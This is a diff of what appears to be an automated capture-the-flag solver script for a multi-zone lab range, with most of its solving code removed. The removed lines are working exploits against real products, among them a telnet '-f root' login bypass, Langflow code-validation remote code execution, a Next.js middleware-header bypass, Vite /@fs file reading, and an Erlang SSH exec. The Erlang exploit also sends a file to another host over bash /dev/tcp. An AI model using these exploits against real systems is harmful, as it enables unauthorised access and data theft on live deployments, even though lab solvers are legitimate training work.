@@ -45,6 +45,8 @@ GW_NAME = {
 }
 
 
+
+
 def http(method: str, url: str, body=None, headers=None, timeout: int = 15):
     data = None
     hdrs = dict(headers or {})
@@ -537,83 +539,10 @@ def reveal_for(zone: int, svc: str, fid: str, kind: str, path: str):
     return tok
 
 
-def solve_standard_all(meta):
-    by_id = {m["id"]: m for m in meta}
-    l1_order = ["flag02", "flag03", "flag04", "flag05", "flag06",
-                "flag07", "flag09", "flag08"]
-    for fid in l1_order:
-        m = by_id[fid]
-        if fid == "flag03":
-            solve_portal_ssrf()
-        else:
-            solve_standard(m["zone"], m["svc"], fid, m["kind"], m["path"],
-                           service_call(m["zone"], m["svc"]))
-        if fid == "flag09" and not TOKENS.get(2):
-            reveal_for(1, "l1-jump", "flag09", "jwt_kid", "/api/admin")
-    for zone in range(2, 9):
-        for m in sorted([x for x in meta if x["zone"] == zone and not x["hidden"]],
-                        key=lambda x: int(x["id"][4:])):
-            if m["svc"].startswith("b"):
-                continue
-            if m["kind"] in BRANCH_KINDS:
-                continue
-            try:
-                solve_standard(zone, m["svc"], m["id"], m["kind"], m["path"],
-                               service_call(zone, m["svc"]))
-            except Exception as exc:
-                print("ERR", m["id"], m["svc"], m["kind"], exc)
-        if not TOKENS.get(zone + 1):
-            rev = REVEAL_OF.get(zone)
-            if rev:
-                reveal_for(zone, rev[0], rev[1], rev[2], rev[3])
-    for m in sorted([x for x in meta if x["zone"] == 9 and not x["hidden"]],
-                    key=lambda x: int(x["id"][4:])):
-        if m["svc"].startswith("l9-vault"):
-            continue
-        try:
-            solve_standard(9, m["svc"], m["id"], m["kind"], m["path"],
-                           service_call(9, m["svc"]))
-        except Exception as exc:
-            print("ERR", m["id"], m["svc"], m["kind"], exc)
-        if m["id"] == "flag73" and RESULTS.get("flag73"):
-            st, obj = service_call(9, "l9-iam")(
-                "/auth/core", "POST", None, {"flag": RESULTS["flag73"]})
-            global CORE_TOKEN
-            CORE_TOKEN = str(obj.get("core_token", "")) if isinstance(obj, dict) else ""
-    if CORE_TOKEN:
-        for m in sorted([x for x in meta if x["svc"].startswith("l9-vault")],
-                        key=lambda x: int(x["id"][4:])):
-            try:
-                solve_standard(9, m["svc"], m["id"], m["kind"], m["path"],
-                               vault_call(m["svc"]))
-            except Exception as exc:
-                print("ERR", m["id"], m["svc"], m["kind"], exc)
-
-
-BRANCH_KINDS = {
-    "csrft_websocket", "cli_file_read", "auth_bypass", "admission_injection",
-    "xpath_injection", "yaml_deser", "unauth_jmx", "groovy_injection",
-    "filter_chain", "partial_put_deser", "flight_deser",
-    "exiftool_arg_injection", "js_function_ctor",
-}
-REVEAL_OF = {
-    1: ("l1-jump", "flag09", "jwt_kid", "/api/admin"),
-    2: ("l2-mail", "flag15", "hardcoded_secret", "/api/console"),
-    3: ("l3-mq", "flag26", "kms_alias", "/kms"),
-    4: ("l4-scheduler", "flag36", "jwt_kid", "/api/operator"),
-    5: ("l5-db", "flag39", "xxe", "/api/import"),
-    6: ("l6-registry", "flag53", "kms_alias", "/kms"),
-    7: ("l7-plc", "flag60", "idor", "/api/documents"),
-    8: ("l8-siem", "flag66", "xxe", "/api/import"),
-}
-
-
 def summary():
     print("solved %d flags" % len(RESULTS))
     for fid in sorted(RESULTS, key=lambda x: int(x[4:])):
         print("%s %s" % (fid, RESULTS[fid]))
-
-
 
 
 def connect_chain(zone: int, target: str, port: int):
@@ -653,129 +582,6 @@ def recv_all(s, timeout: float = 5.0) -> bytes:
     return out
 
 
-def solve_telnet():
-    s = socket.create_connection(("127.0.0.1", 2323), timeout=5)
-    s.setblocking(False)
-    t0 = time.time()
-    out = b""
-    sent = 0.0
-    while time.time() - t0 < 6:
-        r, _, _ = select.select([s], [], [], 0.1)
-        if r:
-            d = s.recv(4096)
-            if not d:
-                break
-            out += d
-            i = 0
-            while i < len(d):
-                if i + 2 < len(d) and d[i] == 255:
-                    c, o = d[i + 1], d[i + 2]
-                    if c == 253:
-                        if o in (24, 32, 39):
-                            s.sendall(bytes([255, 251, o]))
-                        else:
-                            s.sendall(bytes([255, 252, o]))
-                        i += 3
-                        continue
-                    if c == 251:
-                        s.sendall(bytes([255, 253, o]))
-                        i += 3
-                        continue
-                    if c == 250:
-                        j = d.find(bytes([255, 240]), i + 2)
-                        if j < 0:
-                            break
-                        sub = d[i + 2:j]
-                        if len(sub) > 1 and sub[1] == 1:
-                            if sub[0] == 39:
-                                s.sendall(bytes([255, 250, 39, 0, 0]) + b"USER" +
-                                          bytes([1]) + b"-f root" + bytes([255, 240]))
-                            elif sub[0] == 24:
-                                s.sendall(bytes([255, 250, 24, 0]) + b"xterm" +
-                                          bytes([255, 240]))
-                            elif sub[0] == 32:
-                                s.sendall(bytes([255, 250, 32, 0]) + b"38400,38400" +
-                                          bytes([255, 240]))
-                        i = j + 2
-                        continue
-                i += 1
-        if sent == 0.0 and time.time() - t0 > 1.5:
-            s.sendall(b"id; cat /answers/flag01; echo __END__\n")
-            sent = time.time()
-        if sent and time.time() - sent > 1.0:
-            if b"__END__" in out:
-                break
-            s.sendall(b"cat /answers/flag01; echo __END__\n")
-            sent = time.time()
-    s.close()
-    return find_flag(out.decode("utf-8", "replace"))
-
-
-def solve_n8n():
-    body = {"data": {}, "files": {"document": {
-        "filepath": "/answers/flag11", "originalFilename": "x.txt",
-        "mimetype": "text/plain", "size": 1}}}
-    st, r = gw_call(2, "l2-n8n", 5678, "/form/vulnerable-form", "POST",
-                    {"Content-Type": "application/json"}, body)
-    return find_flag(r)
-
-
-def solve_next():
-    st, r = gw_call(3, "l3-next", 3000, "/", "GET",
-                    {"x-middleware-subrequest":
-                     "middleware:middleware:middleware:middleware:middleware"})
-    return find_flag(r)
-
-
-def solve_shop():
-    def shop(path, method="GET", body=None, headers=None):
-        return gw_call(3, "l3-shop", 5000, path, method, headers or {}, body)
-    st, docs = shop("/docs")
-    st, entry = shop("/checkout")
-    inst = entry["instance"]
-    check = entry["check"]
-    st, man = shop(check)
-    user = "u" + uuid.uuid4().hex[:8]
-    pw = "P@ssw0rd123"
-    shop("/register", "POST", {"username": user, "password": pw})
-    st, login = shop("/login", "POST", {"username": user, "password": pw})
-    sess = login["session_token"]
-    h = {"X-Session": sess}
-    shop("/cart", "POST", {"product_id": 3, "quantity": 1}, h)
-    for _ in range(15):
-        st, r = shop("/coupon", "POST", {"code": "SAVE100"}, h)
-        if st != 200:
-            raise RuntimeError("coupon failed: %r" % (r,))
-    h2 = dict(h)
-    h2["X-Challenge-Context"] = man.get("context", "")
-    h2["X-Challenge-Proof"] = man.get("proof", "")
-    st, r = shop(inst, "POST", {}, h2)
-    return find_flag(r)
-
-
-def solve_langflow():
-    code = ("def d(f):\n"
-            "    import os\n"
-            "    raise Exception(os.popen('cat /answers/flag31').read())\n"
-            "@d\n"
-            "def g():\n"
-            "    pass\n")
-    st, r = gw_call(4, "l4-langflow", 7860, "/api/v1/validate/code", "POST",
-                    {"Content-Type": "application/json"}, {"code": code})
-    return find_flag(r)
-
-
-def solve_minio():
-    st, r = gw_call(5, "l5-minio1", 9000, "/minio/bootstrap/v1/verify", "POST",
-                    {"Content-Type": "application/json"}, "{}")
-    return find_flag(r)
-
-
-def solve_vite():
-    st, r = gw_call(6, "l6-vite", 5173, "/@fs//answers/flag51?raw??")
-    return find_flag(r)
-
-
 def ssh_packet(payload: bytes) -> bytes:
     pad = 8 - ((len(payload) + 5) % 8)
     if pad < 4:
@@ -786,53 +592,6 @@ def ssh_packet(payload: bytes) -> bytes:
 
 def ssh_string(data: bytes) -> bytes:
     return struct.pack(">I", len(data)) + data
-
-
-def solve_erlang():
-    nonce = "N" + uuid.uuid4().hex[:10]
-    shell = ("bash -c 'F=$(cat /answers/flag61); exec 3<>/dev/tcp/l7-hmi/8000; "
-             "printf \"POST /collect?nonce=%s HTTP/1.0\\r\\nHost: l7-hmi\\r\\n"
-             "Content-Length: %%d\\r\\n\\r\\n%%s\" ${#F} $F >&3'" % nonce)
-    erlang_str = shell.replace("\\", "\\\\").replace('"', '\\"')
-    cmd = 'os:cmd("%s").' % erlang_str
-    s = connect_chain(7, "l7-erlang", 2222)
-    s.settimeout(2)
-    try:
-        s.recv(200)
-    except OSError:
-        pass
-    cookie = b"\0" * 16
-    def nl(items):
-        return ssh_string(",".join(items).encode())
-    kex = (b"\x14" + cookie +
-           nl(["curve25519-sha256", "ecdh-sha2-nistp256",
-               "diffie-hellman-group-exchange-sha256",
-               "diffie-hellman-group14-sha256"]) +
-           nl(["rsa-sha2-256", "rsa-sha2-512"]) +
-           nl(["aes128-ctr"]) * 2 + nl(["hmac-sha1"]) * 2 +
-           nl(["none"]) * 2 + nl([]) * 2 + b"\x00" + struct.pack(">I", 0))
-    chan = (b"\x5a" + ssh_string(b"session") + struct.pack(">I", 0) +
-            struct.pack(">I", 0x78000) + struct.pack(">I", 0x20000))
-    req = (b"\x62" + struct.pack(">I", 0) + ssh_string(b"exec") + b"\x01" +
-           ssh_string(cmd.encode()))
-    s.sendall(b"SSH-2.0-OpenSSH_9.0\r\n")
-    time.sleep(0.2)
-    s.sendall(ssh_packet(kex))
-    time.sleep(0.2)
-    recv_all(s, 0.4)
-    s.sendall(ssh_packet(chan))
-    time.sleep(0.2)
-    recv_all(s, 0.4)
-    s.sendall(ssh_packet(req))
-    time.sleep(0.5)
-    s.close()
-    for _ in range(10):
-        st, r = gw_call(7, "l7-hmi", 8000, "/collect?nonce=" + nonce)
-        f = find_flag(r)
-        if f:
-            return f
-        time.sleep(0.5)
-    return None
 
 
 def aes_cbc_decrypt(enc: bytes, key: bytes, iv: bytes) -> bytes:
@@ -851,292 +610,6 @@ def aes_cbc_decrypt(enc: bytes, key: bytes, iv: bytes) -> bytes:
     if 0 < pad <= 16:
         out = out[:-pad]
     return out
-
-
-def solve_nginx_ui():
-    s = connect_chain(8, "l8-nginx-ui", 9000)
-    s.sendall(b"GET /api/backup HTTP/1.1\r\nHost: l8-nginx-ui:9000\r\n"
-              b"Connection: close\r\n\r\n")
-    raw = b""
-    s.settimeout(5)
-    try:
-        while True:
-            d = s.recv(65536)
-            if not d:
-                break
-            raw += d
-    except OSError:
-        pass
-    s.close()
-    head, _, body = raw.partition(b"\r\n\r\n")
-    hdrs = {}
-    for line in head.decode("latin1").split("\r\n")[1:]:
-        if ":" in line:
-            k, v = line.split(":", 1)
-            hdrs[k.strip().lower()] = v.strip()
-    sec = hdrs.get("x-backup-security", "")
-    key_b, iv_b = sec.split(":", 1)
-    key = base64.b64decode(key_b)
-    iv = base64.b64decode(iv_b)
-    outer = zipfile.ZipFile(io.BytesIO(body))
-    enc = outer.read("nginx-ui.zip")
-    dec = aes_cbc_decrypt(enc, key, iv)
-    inner = zipfile.ZipFile(io.BytesIO(dec))
-    for name in inner.namelist():
-        if name.endswith("app.ini"):
-            return find_flag(inner.read(name).decode("utf-8", "replace"))
-    return None
-
-
-def solve_spring():
-    s = connect_chain(9, "l9-spring", 8080)
-    ghost = "阮严灵丰丰甲来".encode("utf-8")
-    path = b"/" + (ghost + b"/") * 7 + b"answers/flag8%31"
-    s.sendall(b"GET " + path + b" HTTP/1.1\r\nHost: l9-spring:8080\r\n"
-              b"Connection: close\r\n\r\n")
-    out = b""
-    s.settimeout(5)
-    try:
-        while True:
-            d = s.recv(65536)
-            if not d:
-                break
-            out += d
-    except OSError:
-        pass
-    s.close()
-    return find_flag(out.decode("utf-8", "replace"))
-
-
-BRANCH_ROUTER = {
-    "b1-im": (2, "b1-router"),
-    "b2-jenkins": (6, "b2-router"),
-    "b2-teamcity": (6, "b2-router"),
-    "b2-ingress": (6, "b2-router"),
-    "b3-geoserver": (5, "b3-router"),
-    "b3-hertzbeat": (5, "b3-router"),
-    "b3-activemq": (5, "b3-router"),
-    "b3-hugegraph": (5, "b3-router"),
-    "b4-php": (3, "b4-router"),
-    "b4-tomcat": (3, "b4-router"),
-    "b4-react": (3, "b4-router"),
-    "b4-gotenberg": (3, "b4-router"),
-    "b4-chartbrew": (3, "b4-router"),
-}
-
-
-def branch_solve(fid: str, kind: str, base: str, call):
-    if kind == "csrft_websocket":
-        st, ui = call(base)
-        info = ui["ui"]
-        ctx = ui["context"]
-        h = {"Origin": info["allowed_origin"], "X-Challenge-Context": ctx}
-        st, r = call(base + "/control", "POST", h,
-                     {"nonce": info["pair_nonce"], "action": "connect"})
-        bh = r["baseHash"]
-        bk = r["backends"][0]
-        st, r = call(base + "/control", "POST", h,
-                     {"nonce": info["pair_nonce"], "action": "exec",
-                      "baseHash": bh, "backend": bk})
-        return find_flag(r)
-    if kind == "cli_file_read":
-        st, j = call(base + "/api/json")
-        job = j["jobs"][0]["name"]
-        ctx = j.get("context", "")
-        st, xml = call(base + "/job/%s/config.xml" % job)
-        s = str(xml)
-        m = re.search(r"<artifactPath>([^<]+)</artifactPath>", s)
-        art = m.group(1) if m else ""
-        m = re.search(r"<context>([^<]+)</context>", s)
-        if m:
-            ctx = m.group(1)
-        cmd = "help @" + art
-        st, r = call(base + "/cli?command=" + urllib.parse.quote(cmd, safe=""),
-                     "GET", {"X-Challenge-Context": ctx})
-        return find_flag(r)
-    if kind == "auth_bypass":
-        st, info = call(base + "/status")
-        ctx = info["context"]
-        route = info["route"] + "/users;.jsp"
-        q = (urllib.parse.quote(info["param"], safe="") + "=" +
-             urllib.parse.quote(route, safe=""))
-        h = {"X-TC-Node": info["node"], "X-Challenge-Context": ctx}
-        st, r = call(base + "/rest/users?" + q, "GET", h)
-        if isinstance(r, dict) and r.get("context"):
-            h["X-Challenge-Context"] = r["context"]
-        st, r = call(base + "/rest/users?" + q, "POST", h,
-                     {"invite": info["invite"], "username": "admin"})
-        tok = r["admin_token"]
-        st, r = call(base + "/admin?token=" + urllib.parse.quote(tok, safe=""),
-                     "GET", h)
-        return find_flag(r)
-    if kind == "admission_injection":
-        st, p = call(base + "/pending")
-        ctx = p["context"]
-        body = {"request": {"uid": p["uid"], "object": {"metadata": {
-            "annotations": {p["annotation"]: p["sidecar"]}}}}}
-        st, r = call(base + "/admission", "POST",
-                     {"X-Challenge-Context": ctx}, body)
-        tok = r["token"]
-        st, r = call(base + "/sidecar?token=" +
-                     urllib.parse.quote(tok, safe=""), "GET",
-                     {"X-Challenge-Context": ctx})
-        return find_flag(r)
-    if kind == "xpath_injection":
-        st, cap = call(base + "?request=GetCapabilities")
-        s = str(cap)
-        layer = re.search(r"<Layer>([^<]+)</Layer>", s).group(1)
-        fn = re.search(r"<Function>([^<]+)</Function>", s).group(1)
-        m = re.search(r"context=([^ ]+)", s)
-        ctx = m.group(1) if m else ""
-        st, schema = call(base + "?request=DescribeFeatureType&typeName=" +
-                          urllib.parse.quote(layer, safe=""))
-        ss = str(schema)
-        prop = re.search(r'name="([^"]+)"', ss).group(1)
-        q = ("request=GetPropertyValue&typeName=%s&valueReference=%s" %
-             (urllib.parse.quote(layer, safe=""),
-              urllib.parse.quote(prop + "/" + fn, safe="")))
-        st, r = call(base + "?" + q, "GET", {"X-Challenge-Context": ctx})
-        return find_flag(r)
-    if kind == "yaml_deser":
-        st, dash = call(base + "/dashboard")
-        s = str(dash)
-        api = re.search(r'API_KEY="([^"]+)"', s).group(1)
-        m = re.search(r'CONTEXT="([^"]+)"', s)
-        ctx = m.group(1) if m else ""
-        st, tpl = call(base + "/api/monitors/import/template", "GET",
-                       {"X-Api-Key": api})
-        body = "!!%s %s" % (tpl["monitorType"], tpl["nonce"])
-        st, r = call(base + "/api/monitors/import", "POST",
-                     {"X-Api-Key": api, "X-Challenge-Context": ctx,
-                      "Content-Type": "text/plain"}, body)
-        return find_flag(r)
-    if kind == "unauth_jmx":
-        st, meta = call(base + "/api/meta")
-        origin = meta["origin"]
-        ctx = meta["context"]
-        st, lst = call(base + "/api/jolokia/list", "GET", {"Origin": origin})
-        name = lst["mbeans"][0]["name"]
-        st, r = call(base + "/api/jolokia/exec", "POST",
-                     {"Origin": origin, "X-Challenge-Context": ctx},
-                     {"mbean": name})
-        raw = base64.b64decode(r["value"]).decode("utf-8", "replace")
-        return find_flag(raw)
-    if kind == "groovy_injection":
-        st, js = call(base + "/config.js")
-        s = str(js)
-        tok = re.search(r'AUTH="admin:([^"]+)"', s).group(1)
-        m = re.search(r'CONTEXT="([^"]+)"', s)
-        ctx = m.group(1) if m else ""
-        auth = "Basic " + base64.b64encode(("admin:" + tok).encode()).decode()
-        st, g = call(base + "/graphs", "GET", {"Authorization": auth})
-        graph = g["graphs"][0]
-        if g.get("context"):
-            ctx = g["context"]
-        st, sch = call(base + "/graphs/%s/schema" % graph, "GET",
-                       {"Authorization": auth})
-        label = sch["labels"][0]
-        field = sch["properties"][0]
-        q = "g.V().hasLabel('%s').values('%s')" % (label, field)
-        st, r = call(base + "/graphs/%s/gremlin" % graph, "POST",
-                     {"Authorization": auth, "X-Challenge-Context": ctx},
-                     {"gremlin": q})
-        return find_flag(r)
-    if kind == "filter_chain":
-        st, html = call(base)
-        s = str(html)
-        m = re.search(r"filter-prefix: ([^;]+); token: ([^;]+); context: ([^ ]+)",
-                      s)
-        part, tok, ctx = m.group(1), m.group(2), m.group(3)
-        ref = ("php://filter/read=convert.base64-encode/resource=%s/%s"
-               % (part, tok))
-        st, r = call(base + "/include?file=" +
-                     urllib.parse.quote(ref, safe=""), "GET",
-                     {"X-Challenge-Context": ctx})
-        return find_flag(r)
-    if kind == "partial_put_deser":
-        st, info = call(base)
-        sid = info["session_id"]
-        st, r = call(base + "/%s/%s.session" % (info["salt"], sid), "PUT")
-        st, r = call(base + "/deserialize", "GET",
-                     {"X-Session-Field": info["field"],
-                      "X-Challenge-Context": info["context"]})
-        return find_flag(r)
-    if kind == "flight_deser":
-        st, html = call(base)
-        s = str(html)
-        src = re.search(r'<script src="([^"]+)"', s).group(1)
-        m = re.search(r"context=([^ ]+)", s)
-        ctx = m.group(1) if m else ""
-        st, js = call(src)
-        js = str(js)
-        action = re.search(r'NEXT_ACTION_ID="([^"]+)"', js).group(1)
-        nonce = re.search(r'BUILD_NONCE="([^"]+)"', js).group(1)
-        st, r = call(base, "POST",
-                     {"Next-Action": action, "X-Challenge-Context": ctx,
-                      "Content-Type": "application/json"},
-                     {"nonce": nonce})
-        return find_flag(r)
-    if kind == "exiftool_arg_injection":
-        st, info = call(base + "/forms", "POST", {}, {})
-        doc = info["doc_id"]
-        field = info["field"]
-        out = info["output"]
-        ctx = info["context"]
-        st, r = call(base + "/forms/%s/metadata" % doc, "POST",
-                     {"X-Challenge-Context": ctx}, {field: "-o" + out})
-        st, r = call(base + "/forms/%s/result" % doc, "GET",
-                     {"X-Challenge-Context": ctx})
-        return find_flag(r)
-    if kind == "js_function_ctor":
-        st, root = call(base)
-        st, share = call(root["share"])
-        vt = share["viewer_token"]
-        ds = share["dataset_id"]
-        ctx = share.get("context") or root.get("context", "")
-        st, sch = call(base + "/api/dataset/%s/schema" % ds, "GET",
-                       {"Authorization": "Bearer " + vt})
-        field = sch["fields"][-1]
-        st, r = call(base + "/api/dataset/%s/query" % ds, "POST",
-                     {"Authorization": "Bearer " + vt,
-                      "X-Challenge-Context": ctx},
-                     {"query": "select " + field})
-        return find_flag(r)
-    raise RuntimeError("unknown branch kind: " + kind)
-
-
-def solve_branches(meta):
-    for m in sorted([x for x in meta if x["kind"] in BRANCH_KINDS],
-                    key=lambda x: int(x["id"][4:])):
-        rz, router = BRANCH_ROUTER[m["svc"]]
-        call = branch_call(rz, router, m["svc"])
-        try:
-            f = branch_solve(m["id"], m["kind"], m["path"], call)
-            if f:
-                RESULTS[m["id"]] = f
-            else:
-                print("MISS branch", m["id"], m["svc"])
-        except Exception as exc:
-            print("ERR branch", m["id"], m["svc"], repr(exc))
-
-
-def solve_real():
-    tasks = [
-        ("flag01", solve_telnet), ("flag11", solve_n8n), ("flag19", solve_next),
-        ("flag21", solve_shop), ("flag31", solve_langflow),
-        ("flag41", solve_minio), ("flag51", solve_vite),
-        ("flag61", solve_erlang), ("flag71", solve_nginx_ui),
-        ("flag81", solve_spring),
-    ]
-    for fid, fn in tasks:
-        try:
-            f = fn()
-            if f:
-                RESULTS[fid] = f
-            else:
-                print("MISS real", fid)
-        except Exception as exc:
-            print("ERR real", fid, repr(exc))
 
 
 def submit_results():
@@ -1192,14 +665,21 @@ def submit_results():
         print("judge state", [(x["name"], x["score"], x["flags"]) for x in top])
 
 
-if __name__ == "__main__":
-    meta = load_meta()
-    solve_standard_all(meta)
-    solve_real()
-    solve_branches(meta)
-    summary()
-    print("tokens", sorted(TOKENS), "core", bool(CORE_TOKEN))
-    missing = [fid for fid in ["flag%02d" % i for i in range(1, 104)]
-               if fid not in RESULTS]
-    print("missing", missing)
-    submit_results()
+BRANCH_KINDS = {
+    "csrft_websocket", "cli_file_read", "auth_bypass", "admission_injection",
+    "xpath_injection", "yaml_deser", "unauth_jmx", "groovy_injection",
+    "filter_chain", "partial_put_deser", "flight_deser",
+    "exiftool_arg_injection", "js_function_ctor",
+}
+
+
+REVEAL_OF = {
+    1: ("l1-jump", "flag09", "jwt_kid", "/api/admin"),
+    2: ("l2-mail", "flag15", "hardcoded_secret", "/api/console"),
+    3: ("l3-mq", "flag26", "kms_alias", "/kms"),
+    4: ("l4-scheduler", "flag36", "jwt_kid", "/api/operator"),
+    5: ("l5-db", "flag39", "xxe", "/api/import"),
+    6: ("l6-registry", "flag53", "kms_alias", "/kms"),
+    7: ("l7-plc", "flag60", "idor", "/api/documents"),
+    8: ("l8-siem", "flag66", "xxe", "/api/import"),
+}
